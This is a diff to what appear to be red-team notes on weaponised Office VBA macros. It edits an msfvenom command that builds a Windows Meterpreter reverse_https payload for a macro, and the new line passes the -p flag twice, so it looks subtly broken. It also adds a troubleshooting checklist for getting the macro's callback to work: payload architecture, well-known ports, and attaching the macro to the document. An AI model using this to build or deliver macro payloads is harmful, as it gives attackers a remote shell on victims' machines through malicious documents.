@@ -270,7 +270,7 @@ End Function
 First we need to generate our payload
 
 ```
-msfvenom -p windows/x64/meterpreter/reverse_https LHOST=<LHOST> LPORT=<LPORT> EXITFUNC=thread -f vbapplication
+msfvenom -p windows/meterpreter/reverse_https LHOST=<LHOST> LPORT=<LPORT>  EXITFUNC=thread -p x86 -f vbapplication
 ```
 
 And our vba should be something like that:
@@ -565,3 +565,10 @@ Function MyMacro()
 End Function
 
 ```
+
+# Troubleshooting
+
+* Is the payload we are using x86?
+* Are we communicating on a well known port?
+* Have we tested in a dev environment first?
+* Is the macro attached to the document? Not a global template
